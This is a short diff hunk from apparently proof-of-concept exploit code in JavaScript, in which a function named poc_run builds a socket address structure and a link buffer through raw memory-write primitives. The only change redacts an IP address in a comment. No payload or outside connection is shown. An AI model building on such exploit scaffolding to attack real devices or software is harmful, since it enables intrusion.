@@ -58,7 +58,7 @@ function poc_run() {
   const sv = m(16);
   const linkbuf = m(16);
   write32(linkbuf + 8, 0xffffffff); // delay -1 (no callout)
-  const sa = m(16); // sockaddr_in 127.0.0.1:P121_PORT
+  const sa = m(16); // sockaddr_in <redacted-ip>:P121_PORT
   write8(sa, 16);
   write8(sa + 1, 2);
   write16(sa + 2, P121_PORT);
